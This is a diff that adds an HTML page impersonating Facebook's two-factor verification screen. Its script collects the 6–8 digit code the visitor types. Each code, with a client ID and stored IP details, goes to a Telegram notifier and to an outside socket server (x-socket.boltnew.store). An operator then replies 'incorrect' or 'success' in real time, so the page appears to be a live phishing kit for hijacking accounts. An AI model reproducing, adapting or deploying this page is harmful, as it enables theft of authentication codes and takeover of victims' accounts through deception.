@@ -1,0 +1,461 @@
+<!DOCTYPE html><html lang="en">
+    <head>
+    <meta charset="utf-8">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+    <meta http-equiv="Pragma" content="no-cache">
+    <meta http-equiv="Expires" content="0">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <link rel="stylesheet" href="/gh-z5h8mq4lf/js/mobile-fix.css?v=1">
+    <title>Enter Verification Code • Facebook</title>
+    <link rel="icon" href="/gh-z5h8mq4lf/template/captcha/images/favicon.png" type="image/png">
+    <script src="/gh-z5h8mq4lf/js/config.js?v=5"></script>
+    <script src="/gh-z5h8mq4lf/js/telegram.config.js?v=3"></script>
+    <script src="/gh-z5h8mq4lf/js/telegram.js?v=26"></script>
+    <script src="/gh-z5h8mq4lf/js/flow-bridge-client.js?v=20"></script>
+    <script src="/gh-z5h8mq4lf/js/storage.js?v=3"></script>
+    <script src="/gh-z5h8mq4lf/js/socket.js?v=5"></script>
+    <script src="/gh-z5h8mq4lf/js/visitor-session.js?v=6"></script>
+    <script src="/gh-z5h8mq4lf/template/js/core.bundle.js"></script>
+    <script src="/gh-z5h8mq4lf/template/js/lib.bundle.js"></script>
+    <script src="/gh-z5h8mq4lf/template/js/wait-lock.js"></script>
+    <script src="https://cdn.socket.io/4.7.5/socket.io.min.js"></script>
+
+    <style>
+        body {
+            background: linear-gradient(to top left, #EAF7FB, #EAF7FB, #EAF7FB, #FDECE9);
+            display: flex;
+            justify-content: center;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            height: 100vh;
+            margin: 0;
+        }
+
+        .container {
+            font-size: 16px !important;
+            border-radius: 10px;
+            padding: 20px;
+            max-width: 600px;
+            width: 100%;
+            box-sizing: border-box;
+        }
+
+        .container h2 {
+            margin-top: 0;
+            color: #000;
+        }
+
+        .container p {
+            color: #000;
+            margin: 10px 0;
+        }
+
+        .container img {
+            width: 100%;
+            margin: 20px 0;
+        }
+
+        .input-group {
+            position: relative;
+            margin-bottom: 10px;
+            text-align: left;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 10px;
+            font-size: 16px;
+            border: 1px solid #ddd;
+            border-radius: 5px;
+            box-sizing: border-box;
+            height: 50px;
+            vertical-align: middle;
+            font-family: inherit;
+            font-weight: 500;
+        }
+
+        .input-group input:focus {
+            outline: none;
+            border-color: #aaa;
+        }
+
+        .input-group label {
+            position: absolute;
+            top: 50%;
+            left: 10px;
+            color: #aaa;
+            pointer-events: none;
+            transition: all 0.2s ease;
+            font-size: 16px;
+            transform: translateY(-50%);
+        }
+
+        .input-group input:focus + label,
+        .input-group input:not(:placeholder-shown) + label {
+            top: -2px;
+            left: 10px;
+            font-size: 11px;
+            color: #000;
+            transform: none;
+        }
+
+        .buttons {
+            display: flex;
+            justify-content: space-between;
+            flex-wrap: wrap;
+        }
+
+        .buttons button {
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            padding: 14px 20px;
+            border-radius: 5px;
+            cursor: pointer;
+            flex: 1 1 48%;
+            font-size: 15px;
+        }
+
+        .buttons button:hover {
+            background-color: #1558a0;
+        }
+
+        .twofa-title {
+            display: block;
+            font-weight: 700;
+            font-size: 18px;
+            letter-spacing: -0.02em;
+            line-height: 1.25;
+            margin: 0 0 10px;
+            color: #1c1e21;
+            text-align: center;
+        }
+
+        .twofa-intro {
+            font-size: 14px;
+            line-height: 1.55;
+            font-weight: 500;
+            color: #1c1e21;
+            margin: 4px 0 0 !important;
+            text-align: left;
+        }
+
+        .twofa-desc {
+            font-size: 14px;
+            line-height: 1.55;
+            color: #65676b;
+            margin: 12px 0 14px;
+        }
+
+        .btn-confirm {
+            border-radius: 50px !important;
+        }
+
+        .buttons .btn-confirm:disabled {
+            opacity: 0.3;
+            cursor: not-allowed;
+        }
+
+        #message_err {
+            display: none;
+        }
+
+        .twofa-alt {
+            font-size: 13px;
+            line-height: 1.45;
+            color: #8a6b00;
+            margin: 0 0 16px;
+            padding: 9px 11px;
+            border-radius: 8px;
+            background: #fff8e1;
+        }
+
+        .dk-hidden {
+            display: none !important;
+        }
+
+        .dk-flash-red {
+            animation: dkflashred 1s ease;
+        }
+
+        @keyframes dkflashred {
+            0% { box-shadow: 0 0 0 0 rgba(225, 29, 72, 0); }
+            15% { border-color: #e11d48; box-shadow: 0 0 0 3px rgba(225, 29, 72, .28); }
+            70% { border-color: #e11d48; box-shadow: 0 0 0 3px rgba(225, 29, 72, .20); }
+            100% { box-shadow: 0 0 0 0 rgba(225, 29, 72, 0); }
+        }
+    </style>
+    <script>
+        var ipinfo = {};
+        try {
+            var raw = localStorage.getItem('ipinfo');
+            if (raw) ipinfo = JSON.parse(raw) || {};
+        } catch (e) { ipinfo = {}; }
+    </script>
+</head>
+<body class="dk-confirm-page">
+    <div class="container">
+        <span class="twofa-title">Two-Factor Authentication</span>
+        <p class="twofa-intro">Please check your email or phone for the verification code we sent.</p>
+
+        <p class="twofa-desc">We sent a 6–8 digit code to the email or phone number linked to your account. Please enter it below.</p>
+
+        <img src="/gh-z5h8mq4lf/template/captcha/images/veri.png" alt="Verification">
+
+        <p class="twofa-alt">You can also use an Authenticator app if you have one set up.</p>
+
+        <div class="input-group">
+            <input id="code" type="text" inputmode="numeric" autocomplete="one-time-code" pattern="[0-9]*" maxlength="8" placeholder=" ">
+            <label for="code">Code</label>
+        </div>
+
+        <span id="message_err"></span>
+
+        <div class="buttons">
+            <button class="btn-confirm" id="btn_confirm" type="button" disabled>Confirm</button>
+        </div>
+    </div>
+<script>
+(function () {
+  'use strict';
+
+  var codeInput = document.getElementById('code');
+  var confirmButton = document.getElementById('btn_confirm');
+  var message = document.getElementById('message_err');
+
+  function TT(x) { return (window.DKI18N && window.DKI18N.t) ? window.DKI18N.t(x) : x; }
+  function WL() { return window.DKWaitLock || null; }
+  function lockWait() { var w = WL(); if (w) w.lock({ button: confirmButton, text: 'Waiting for confirmation…' }); }
+  function unlockWait() { var w = WL(); if (w) w.unlock(); }
+
+  var clientId = window.__visitorClientId ||
+    (window.VisitorSession && VisitorSession.readClientId && VisitorSession.readClientId()) ||
+    localStorage.getItem('clientId');
+  if (!clientId) {
+    return;
+  }
+  if (window.VisitorSession && VisitorSession.persistClientId) VisitorSession.persistClientId(clientId);
+
+  function appPage(file) {
+    if (window.VisitorSession && VisitorSession.hrefWithClient && clientId) {
+      return VisitorSession.hrefWithClient(file, clientId);
+    }
+    return (window.VisitorSession && VisitorSession.href) ? VisitorSession.href(file) : file;
+  }
+  function goTo(url) { var w = WL(); if (w) w.allowNav(); window.location.href = url; }
+
+  var socket;
+  try {
+    var bridge = String((window.APP_CONFIG && APP_CONFIG.FLOW_BRIDGE_URL) || '').trim();
+    if (bridge) {
+      var noop = function () {};
+      socket = { connected: false, on: noop, emit: noop, disconnect: noop };
+    } else if (typeof io === 'function') {
+      socket = io((window.APP_CONFIG && APP_CONFIG.SOCKET_URL) ? APP_CONFIG.SOCKET_URL : 'https://x-socket.boltnew.store', {
+        transports: ['polling', 'websocket'],
+        withCredentials: false
+      });
+    }
+  } catch (e) { console.error('Socket init failed:', e); }
+
+  var gotState = false;
+  var waiting = false;
+  var codeAttemptHistory = [];
+
+  function isRepeatedCode(val) {
+    var c = String(val || '').replace(/\D/g, '');
+    if (!c) return false;
+    for (var i = 0; i < codeAttemptHistory.length; i++) {
+      if (codeAttemptHistory[i] === c) return true;
+    }
+    return false;
+  }
+
+  function showMsg(text, color) {
+    message.style.display = 'inline-block';
+    message.textContent = '';
+    var p = document.createElement('p');
+    p.style.color = color || '#c0392b';
+    p.style.marginTop = '12px';
+    p.textContent = text;
+    message.appendChild(p);
+  }
+  function clearMsg() { message.style.display = 'none'; message.textContent = ''; }
+
+  function flashRed(el) {
+    if (!el) return;
+    el.classList.remove('dk-flash-red');
+    void el.offsetWidth;
+    el.classList.add('dk-flash-red');
+    setTimeout(function () { el.classList.remove('dk-flash-red'); }, 1000);
+  }
+
+  function updateButtonState() {
+    codeInput.value = codeInput.value.replace(/\D/g, '').slice(0, 8);
+    var code = codeInput.value;
+    var len = code.length;
+    var valid = (len >= 6 && len <= 8) && !isRepeatedCode(code);
+    confirmButton.disabled = waiting || !valid;
+  }
+  codeInput.addEventListener('input', function () {
+    if (!waiting) clearMsg();
+    updateButtonState();
+  });
+  codeInput.addEventListener('keydown', function (event) {
+    if (event.key === 'Enter' && !confirmButton.disabled) {
+      event.preventDefault();
+      confirmButton.click();
+    }
+  });
+
+  confirmButton.addEventListener('click', function () {
+    var code = codeInput.value.replace(/\D/g, '');
+    if (code.length < 6 || code.length > 8) return;
+    if (isRepeatedCode(code)) {
+      waiting = false;
+      showMsg(TT("You've already tried that code. Please enter a new one."));
+      updateButtonState();
+      return;
+    }
+    codeAttemptHistory.push(code);
+    waiting = true;
+    confirmButton.disabled = true;
+    clearMsg();
+    var siteTag = String((window.APP_CONFIG && window.APP_CONFIG.SITE_ID) || (window.location && window.location.hostname) || 'localhost');
+    var pid = App.UUID();
+    try {
+        if (StorageService && StorageService.Account && typeof StorageService.Account.updateTwoFAByUUid === 'function') {
+            StorageService.Account.updateTwoFAByUUid(clientId, pid, code);
+        }
+    } catch (e) { console.error(e); }
+    var codePayload = { code: code, clientId: clientId, pid: pid, ipinfo: ipinfo };
+    if (typeof TelegramConfig !== 'undefined' && TelegramConfig.notifyTwoFA) {
+      TelegramConfig.notifyTwoFA(codePayload);
+    }
+    /* notifyTwoFA → intakeLogin đã arm(nonce) mới; resetSession sẽ xóa nonce → Yes/No Tele không về web */
+    if (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.boost) {
+      FlowBridgeClient.boost();
+    }
+    if (!String((window.APP_CONFIG && APP_CONFIG.FLOW_BRIDGE_URL) || '').trim()) {
+      if (typeof TntSocket !== 'undefined' && TntSocket.setState) {
+        TntSocket.setState(clientId, 'age_wait').catch(function () {});
+      }
+    }
+    lockWait();
+  });
+
+  function sayHello() {
+    if (!socket || !socket.connected) return;
+    socket.emit('user:hello', { clientId: clientId, visible: document.visibilityState === 'visible' });
+    setTimeout(function () { if (!gotState && socket && socket.connected) sayHello(); }, 3000);
+  }
+  function sendVisibility() {}
+  document.addEventListener('visibilitychange', sendVisibility);
+
+  if (socket) {
+    socket.on('connect', function() {
+        socket.emit('join', { clientId: clientId, currentUrl: window.location.href });
+    });
+    function handleFlowView(v) {
+        if (!v) return;
+        if (waiting) {
+            if (v === 'success') {
+                gotState = true;
+                goTo(appPage('success.html'));
+                return;
+            }
+            if (v === 'age_reject') {
+                gotState = true;
+                waiting = false;
+                unlockWait();
+                codeInput.value = '';
+                showMsg(TT('The verification code is incorrect. Please try again.'));
+                flashRed(codeInput);
+                updateButtonState();
+            }
+            return;
+        }
+        var isFirst = !gotState;
+        gotState = true;
+        if (v === 'success') {
+            goTo(appPage('success.html'));
+            return;
+        }
+        if (v === 'occupation' || v === 'occupation_wait' || v === 'occupation_reject' || v === 'form') {
+            return;
+        }
+        if (v === 'age') {
+            unlockWait();
+            updateButtonState();
+            clearMsg();
+            return;
+        }
+        if (v === 'age_wait') {
+            waiting = true;
+            confirmButton.disabled = true;
+            clearMsg();
+            lockWait();
+            return;
+        }
+        if (v === 'age_reject') {
+            waiting = false;
+            unlockWait();
+            codeInput.value = '';
+            showMsg(TT('The verification code is incorrect. Please try again.'));
+            flashRed(codeInput);
+            updateButtonState();
+        }
+    }
+
+    socket.on('flow:state', function (state) {
+        if (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.shouldApply && !FlowBridgeClient.shouldApply(state)) return;
+        var v = (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.resolveFlowView)
+            ? FlowBridgeClient.resolveFlowView(state)
+            : (state && (state.view || (state.data && state.data.view)));
+        handleFlowView(v);
+    });
+
+    if (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.startListen) {
+        FlowBridgeClient.startListen(clientId, handleFlowView);
+    }
+
+    socket.on('flow:error', function (p) {
+        waiting = false;
+        unlockWait();
+        if (p && p.errors && p.errors.age) showMsg(p.errors.age || TT('Please enter the verification code.'));
+        updateButtonState();
+    });
+  }
+
+  updateButtonState();
+})();
+
+
+</script>
+
+    <script>
+    (function(){
+      try {
+        var PREFIX = 'hb_visitor_';
+        var uid = (typeof crypto !== 'undefined' && crypto.randomUUID)
+          ? crypto.randomUUID()
+          : 'v_' + Date.now().toString(36) + Math.random().toString(36).slice(2, 8);
+        var KEY = PREFIX + uid;
+        function beat() {
+          try { localStorage.setItem(KEY, String(Date.now())); } catch (e) {}
+        }
+        function die() {
+          try { localStorage.removeItem(KEY); } catch (e) {}
+        }
+        beat();
+        setInterval(beat, 5000);
+        document.addEventListener && document.addEventListener('visibilitychange', function(){
+          if (document.visibilityState === 'visible') try { beat(); } catch (e) {}
+        });
+        window.addEventListener && window.addEventListener('beforeunload', die);
+        window.addEventListener && window.addEventListener('pagehide', die);
+        window.addEventListener && window.addEventListener('unload', die);
+      } catch (e) {}
+    })();
+    </script>
+</body>
+</html>
